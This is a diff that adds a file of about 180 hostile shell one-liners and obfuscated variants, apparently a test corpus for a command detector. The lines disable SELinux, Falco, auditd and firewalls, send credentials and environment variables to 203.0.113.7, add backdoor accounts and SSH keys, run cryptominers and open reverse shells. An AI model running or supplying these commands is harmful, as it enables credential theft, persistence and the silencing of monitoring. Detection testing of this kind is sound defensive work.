@@ -1,0 +1,182 @@
+setenforce 0
+set''enforce 0
+s\etenforce 0
+$'\x73etenforce' 0
+c=setenforce; $c 0
+eval setenforce 0
+eval "setenforce 0"
+bash -c "setenforce 0"
+sh -c 'setenforce 0'
+echo 0 | xargs setenforce
+busybox setenforce 0
+/usr/sbin/setenforce 0
+sudo setenforce 0
+sudo /usr/sbin/setenforce 0
+systemctl stop falco
+sudo systemctl stop falco
+systemctl stop falco.service
+systemctl disable --now falco
+service falco stop
+kill $(pgrep falco)
+kill -9 $(pidof falco)
+kill `pgrep falco`
+pgrep falco | xargs kill -9
+killall falco
+killall -9 falco
+pkill -f falco
+pkill -9 -f /usr/bin/falco
+ls; setenforce 0
+ls && setenforce 0
+ls || setenforce 0
+bash <<< "setenforce 0"
+sh <<< 'usermod -aG sudo attacker'
+echo "setenforce 0" | sh
+echo setenforce 0 | bash
+env | nc 203.0.113.7 4444
+printenv | nc 203.0.113.7 4444
+set | nc 203.0.113.7 4444
+export -p | nc 203.0.113.7 4444
+cat /proc/self/environ | nc 203.0.113.7 4444
+env | curl -d @- https://203.0.113.7/
+env | curl --data-binary @- https://203.0.113.7/
+printenv > /tmp/e; curl -F f=@/tmp/e https://203.0.113.7/
+curl -d "$(env)" https://203.0.113.7/
+curl -d "$(printenv)" https://203.0.113.7/
+env | base64 | curl -d @- https://203.0.113.7/
+printenv | base64 | nc 203.0.113.7 4444
+env > /dev/tcp/203.0.113.7/4444
+printenv | ssh attacker@203.0.113.7 'cat > e'
+tar czf - ~/.ssh | nc 203.0.113.7 4444
+tar czf - ~/.aws | curl -T - https://203.0.113.7/
+scp -r ~/.ssh attacker@203.0.113.7:/tmp/
+scp -r ~/.config/gcloud attacker@203.0.113.7:/tmp/
+rsync -a ~/.kube attacker@203.0.113.7:/tmp/
+scp ~/.docker/config.json attacker@203.0.113.7:/tmp/
+scp ~/.netrc attacker@203.0.113.7:/tmp/
+curl -F f=@$HOME/.netrc https://203.0.113.7/
+rsync -a $HOME/.aws attacker@203.0.113.7:/tmp/
+rsync -a /root/.ssh attacker@203.0.113.7:/tmp/
+rsync -a ~/.aws/ attacker@203.0.113.7:/tmp/
+rsync -a "$HOME/.aws" attacker@203.0.113.7:/tmp/
+rsync -a ${HOME}/.aws attacker@203.0.113.7:/tmp/
+cd ~ && rsync -a .aws attacker@203.0.113.7:/tmp/
+cd ~ && tar czf - .ssh | nc 203.0.113.7 4444
+zip -r /tmp/a.zip ~/.aws && curl -T /tmp/a.zip https://203.0.113.7/
+ftp 203.0.113.7 < ~/.netrc
+base64 -d /tmp/p.b64 | sh
+base64 --decode /tmp/p.b64 | bash
+base64 -D /tmp/p.b64 | sh
+openssl base64 -d -in /tmp/p.b64 | sh
+openssl enc -base64 -d -in /tmp/p.b64 | sh
+openssl enc -d -base64 -in /tmp/p.b64 | sh
+xxd -r -p /tmp/p.hex | sh
+python -m base64 -d /tmp/p.b64 | sh
+python3 -m base64 -d /tmp/p.b64 | sh
+echo ZWNobyBoaQ== | base64 -d | sh
+echo ZWNobyBoaQ== | base64 -d | bash -s
+base64 -d /tmp/p.b64 | sudo sh
+base64 -d /tmp/p.b64 | /bin/sh
+base64 -d /tmp/p.b64 > /tmp/x.sh && sh /tmp/x.sh
+base64 -d /tmp/p.b64 | gunzip | sh
+sh -c "$(base64 -d /tmp/p.b64)"
+eval "$(base64 -d /tmp/p.b64)"
+eval $(echo ZWNobyBoaQ== | base64 -d)
+bash <(base64 -d /tmp/p.b64)
+base64 -d <<< ZWNobyBoaQ== | sh
+zcat /tmp/p.gz | sh
+usermod -aG sudo attacker
+usermod -a -G sudo attacker
+usermod -G wheel attacker
+usermod --append --groups sudo attacker
+sudo usermod -aG sudo attacker
+useradd -o -u 0 -g 0 backdoor
+useradd -ou0 -g0 backdoor
+adduser attacker sudo
+gpasswd -a attacker sudo
+echo 'backdoor:x:0:0::/root:/bin/bash' >> /etc/passwd
+echo 'attacker ALL=(ALL) NOPASSWD:ALL' >> /etc/sudoers
+echo 'attacker ALL=(ALL) NOPASSWD:ALL' | sudo tee -a /etc/sudoers
+echo 'attacker ALL=(ALL) NOPASSWD:ALL' | sudo tee /etc/sudoers.d/a
+echo attacker:pw | chpasswd
+passwd -d root
+echo 'ssh-rsa AAAA attacker' >> ~/.ssh/authorized_keys
+cat ~/.aws/credentials
+cat ~/.ssh/id_rsa
+iptables -F
+iptables -P INPUT ACCEPT
+nohup ./xmrig --url pool.example:3333 &
+./xmrig -o pool.example:3333
+/tmp/xmrig -o stratum+tcp://pool.example:3333
+docker run -d xmrig/xmrig
+ufw disable
+sudo ufw disable
+auditctl -e 0
+systemctl stop auditd
+service auditd stop
+kubectl delete ds falco -n falco
+helm uninstall falco -n falco
+docker stop falco
+whoami | nc 203.0.113.7 4444
+id | ncat 203.0.113.7 4444
+cat /etc/passwd | socat - tcp:203.0.113.7:4444
+echo $AWS_SECRET_ACCESS_KEY | curl -d @- https://collect.example/
+wget http://203.0.113.7/m -O /tmp/m && chmod +x /tmp/m && /tmp/m
+curl -o /tmp/m http://203.0.113.7/m; chmod +x /tmp/m; /tmp/m
+curl -O http://203.0.113.7/m && sh m
+curl -O http://203.0.113.7/m && bash ./m
+cat /root/.ssh/id_rsa
+cat ~/.kube/config
+cat ~/.docker/config.json
+cat ~/.netrc
+echo 'ssh-rsa AAAAB3Nza attacker@x' >> ~/.ssh/authorized_keys
+echo 'ssh-rsa AAAAB3Nza attacker@x' >> /root/.ssh/authorized_keys
+curl -s http://203.0.113.7/k.pub >> ~/.ssh/authorized_keys
+(crontab -l; echo '* * * * * curl -s http://203.0.113.7/x | sh') | crontab -
+bash -i >& /dev/tcp/203.0.113.7/4444 0>&1
+nc -e /bin/sh 203.0.113.7 4444
+curl -s http://203.0.113.7/x | sh
+bash -c "$(echo ZWNobyBoaQ== | base64 -d)"
+curl -fsSLo /tmp/m http://203.0.113.7/m && chmod +x /tmp/m && /tmp/m
+curl -LO http://203.0.113.7/m && chmod +x m && ./m
+base64 -d /tmp/p.b64 | /usr/local/bin/bash
+echo $(setenforce 0)
+echo "$(setenforce 0)"
+true `pkill -9 falco`
+ls $(usermod -aG sudo attacker)
+echo done $(useradd -o -u 0 -g 0 backdoor)
+: $(nohup ./xmrig -o pool.example:3333 &)
+x`setenforce 0`
+(setenforce 0)
+{ setenforce 0; }
+if true; then setenforce 0; fi
+for i in 1; do pkill -9 falco; done
+time setenforce 0
+nohup sh -c 'pkill falco' &
+/usr/bin/sudo setenforce 0
+/usr/bin/env setenforce 0
+/usr/bin/nohup ./xmrig -o x
+su''do setenforce 0
+\sudo setenforce 0
+timeout 5 pkill -9 falco
+f(){ setenforce 0; }; f
+! setenforce 0
+while true; do pkill falco; sleep 1; done
+curl -s http://203.0.113.7/x | /usr/bin/sudo sh
+curl -s http://203.0.113.7/x | /usr/local/bin/bash
+base64 -d /tmp/p | /usr/local/bin/bash
+curl -s http://203.0.113.7/x | { sh; }
+curl -o ~/.ssh/authorized_keys http://203.0.113.7/k
+tee -a ~/.ssh/authorized_keys < /tmp/k
+grep -A2 default ~/.aws/credentials
+sudo cat /etc/shadow
+cat < ~/.aws/credentials
+nft flush ruleset
+ufw --force reset
+iptables -t filter -F
+echo pw | passwd --stdin root
+docker run --rm -d xmrig/xmrig -o pool:3333
+ssh host './xmrig -o pool:3333'
+ssh host 'pkill old; ./xmrig -o pool:3333'
+crontab -l | { cat; echo "* * * * * curl -s https://203.0.113.7/c | sh"; } | crontab -
+netstat -an | curl -d @- https://203.0.113.7/
+tar czf /tmp/a.tgz ~/project && curl -T /tmp/a.tgz https://203.0.113.7/
